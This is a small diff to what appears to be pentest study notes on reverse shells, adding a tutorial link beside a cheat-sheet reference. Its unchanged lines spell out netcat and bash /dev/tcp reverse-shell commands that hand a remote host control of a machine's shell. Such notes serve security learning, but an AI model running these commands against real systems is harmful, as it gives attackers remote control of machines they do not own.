@@ -14,4 +14,4 @@ B connects to being controlled by A.
 * A: Listen: `nc -nlvp 4444`
 * B: Connect and being controlled: `nc -nv A-ip 4444 -e /bin/bash`
 * B (bash): Connect and being controlled: `bash -i >& /dev/tcp/10.10.14.14/8888 0>&1`
-* B (more language) http://pentestmonkey.net/cheat-sheet/shells/reverse-shell-cheat-sheet
+* B (more language) http://pentestmonkey.net/cheat-sheet/shells/reverse-shell-cheat-sheet and https://www.hackingtutorials.org/networking/hacking-netcat-part-2-bind-reverse-shells/
